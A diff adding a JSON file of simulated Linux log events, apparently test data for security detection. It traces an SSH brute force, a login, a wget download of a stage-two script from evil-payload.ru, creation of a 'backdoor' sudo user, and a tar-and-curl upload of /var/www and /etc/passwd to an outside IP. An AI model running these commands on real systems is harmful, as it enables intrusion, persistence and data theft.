@@ -1,0 +1,19 @@
+[
+  {"timestamp": "2026-06-29T11:00:00+00:00", "host": "web-prod-02", "program": "sshd", "source_ip": "185.220.101.45", "message": "Failed password for invalid user root from 185.220.101.45 port 44012 ssh2", "source": "linux"},
+  {"timestamp": "2026-06-29T11:00:06+00:00", "host": "web-prod-02", "program": "sshd", "source_ip": "185.220.101.45", "message": "Failed password for invalid user root from 185.220.101.45 port 44018 ssh2", "source": "linux"},
+  {"timestamp": "2026-06-29T11:00:12+00:00", "host": "web-prod-02", "program": "sshd", "source_ip": "185.220.101.45", "message": "Failed password for invalid user admin from 185.220.101.45 port 44025 ssh2", "source": "linux"},
+  {"timestamp": "2026-06-29T11:00:18+00:00", "host": "web-prod-02", "program": "sshd", "source_ip": "185.220.101.45", "message": "Failed password for invalid user admin from 185.220.101.45 port 44031 ssh2", "source": "linux"},
+  {"timestamp": "2026-06-29T11:00:24+00:00", "host": "web-prod-02", "program": "sshd", "source_ip": "185.220.101.45", "message": "Failed password for invalid user deploy from 185.220.101.45 port 44040 ssh2", "source": "linux"},
+  {"timestamp": "2026-06-29T11:00:30+00:00", "host": "web-prod-02", "program": "sshd", "source_ip": "185.220.101.45", "message": "Failed password for invalid user deploy from 185.220.101.45 port 44051 ssh2", "source": "linux"},
+  {"timestamp": "2026-06-29T11:00:36+00:00", "host": "web-prod-02", "program": "sshd", "source_ip": "185.220.101.45", "message": "Failed password for invalid user deploy from 185.220.101.45 port 44062 ssh2", "source": "linux"},
+  {"timestamp": "2026-06-29T11:00:42+00:00", "host": "web-prod-02", "program": "sshd", "source_ip": "185.220.101.45", "message": "Failed password for invalid user deploy from 185.220.101.45 port 44070 ssh2", "source": "linux"},
+
+  {"timestamp": "2026-06-29T11:00:50+00:00", "host": "web-prod-02", "program": "sshd", "source_ip": "185.220.101.45", "user": "deploy", "message": "Accepted password for deploy from 185.220.101.45 port 44085 ssh2", "source": "linux"},
+
+  {"timestamp": "2026-06-29T11:01:05+00:00", "host": "web-prod-02", "program": "bash", "user": "deploy", "command": "wget http://evil-payload.ru/stage2.sh -O /tmp/.s && chmod +x /tmp/.s", "message": "user shell command", "source": "linux"},
+
+  {"timestamp": "2026-06-29T11:01:30+00:00", "host": "web-prod-02", "program": "sudo", "user": "deploy", "command": "/usr/sbin/useradd -m -s /bin/bash backdoor", "message": "deploy : TTY=pts/1 ; PWD=/tmp ; USER=root ; COMMAND=/usr/sbin/useradd -m -s /bin/bash backdoor", "source": "linux"},
+  {"timestamp": "2026-06-29T11:01:36+00:00", "host": "web-prod-02", "program": "sudo", "user": "deploy", "command": "/usr/sbin/usermod -aG sudo backdoor", "message": "deploy : TTY=pts/1 ; PWD=/tmp ; USER=root ; COMMAND=/usr/sbin/usermod -aG sudo backdoor", "source": "linux"},
+
+  {"timestamp": "2026-06-29T11:02:10+00:00", "host": "web-prod-02", "program": "bash", "user": "backdoor", "command": "tar czf - /var/www /etc/passwd | curl -k -X POST --data-binary @- https://91.108.4.1:443/upload", "message": "data exfiltration", "source": "linux"}
+]
